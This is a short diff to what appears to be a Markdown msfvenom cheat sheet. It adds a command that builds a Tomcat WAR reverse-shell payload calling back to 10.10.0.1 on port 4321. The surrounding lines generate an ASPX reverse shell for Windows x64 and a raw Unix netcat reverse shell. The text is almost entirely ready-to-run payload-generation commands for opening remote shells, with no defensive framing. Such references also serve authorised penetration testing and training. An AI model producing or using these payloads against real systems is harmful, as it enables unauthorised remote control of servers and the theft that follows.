@@ -9,6 +9,9 @@ https://redteamtutorials.com/2018/10/24/msfvenom-cheatsheet/
 ##### x64
 `msfvenom -p windows/x64/shell_reverse_tcp LHOST="ip" LPORT=4242 -f aspx > shell.aspx`
 
+### Tomcat WAR
+`msfvenom -p java/shell_reverse_tcp lhost=10.10.0.1 lport=4321 -f war -o pwn.war`
+
 ### Output as Raw
 `msfvenom -p cmd/unix/reverse_netcat lhost=LOCALIP lport=8888 R`
 
